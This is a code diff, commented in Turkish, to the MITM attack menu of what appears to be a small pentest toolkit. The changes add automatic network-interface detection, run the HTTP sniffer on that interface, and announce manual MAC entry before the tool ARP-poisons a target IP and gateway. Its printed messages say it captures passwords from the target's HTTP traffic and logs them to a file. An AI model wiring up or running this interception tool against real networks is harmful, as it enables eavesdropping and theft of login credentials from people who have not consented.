@@ -5,7 +5,7 @@ from port_scanner import port_scan_menu
 from banner_grabber import banner_grab_menu
 from sniffer import HTTPSniffer
 from arp_poison import ARPPoison
-import threading
+from scapy.all import conf as scapy_conf
 import os
 
 def scan(dest_ip):
@@ -93,12 +93,13 @@ def combined_scan_menu():
 
 # ============= MITM SALDIRISI MENÜSÜ =============
 def mitm_attack_menu():
-    """MITM saldırısını başlat"""
+    """MITM saldırısını başlat (manuel MAC girişli)"""
     print("\n" + "=" * 50)
     print("       MITM SALDIRISI MODÜLÜ")
     print("=" * 50)
     print("[!] Bu modül ARP poisoning ile hedefin trafiğini dinler")
     print("[!] Hedef cihazın HTTP trafiğindeki şifreleri yakalar")
+    print("[!] Eğer MAC adresi otomatik bulunamazsa, manuel giriş istenir")
     print("-" * 50)
     
     target = input("\n[?] Hedef IP adresi: ")
@@ -114,22 +115,24 @@ def mitm_attack_menu():
     print("\n[+] MITM saldırısı başlatılıyor...")
     print("[!] Bu işlem root yetkisi gerektirir!")
     
+    # Hedefe giden interface'i önceden tespit et
+    iface, _, _ = scapy_conf.route.route(target)
+    print(f"[+] Kullanılacak interface: {iface}")
+
     # ARP poisoning ve Sniffer nesnelerini oluştur
     poisoner = ARPPoison()
     sniffer = HTTPSniffer()
-    
-    # Sniffer'ı ayrı bir thread'de başlat
-    sniff_thread = threading.Thread(target=sniffer.start, daemon=True)
-    sniff_thread.start()
-    
-    # ARP poisoning'i başlat
+
+    # Sniffer'ı doğru interface'de başlat
+    sniffer.start(iface=iface)
+
+    # ARP poisoning'i başlat (MAC'ler otomatik veya manuel istenecek)
     poisoner.start(target, gateway)
     
     print("\n" + "=" * 50)
     print("       MITM AKTİF - DİNLEMEDE")
     print("=" * 50)
     print("[!] Hedef cihazda HTTP kullanan bir siteye giriş yapın")
-    print("[!] Örnek: http://testphp.vulnweb.com/login.php")
     print("[!] Yakalanan şifreler ekranda görünecek")
     print("[!] Log dosyası: captured_logs.txt")
     print("\n[!] Durdurmak için Enter'a basın...")
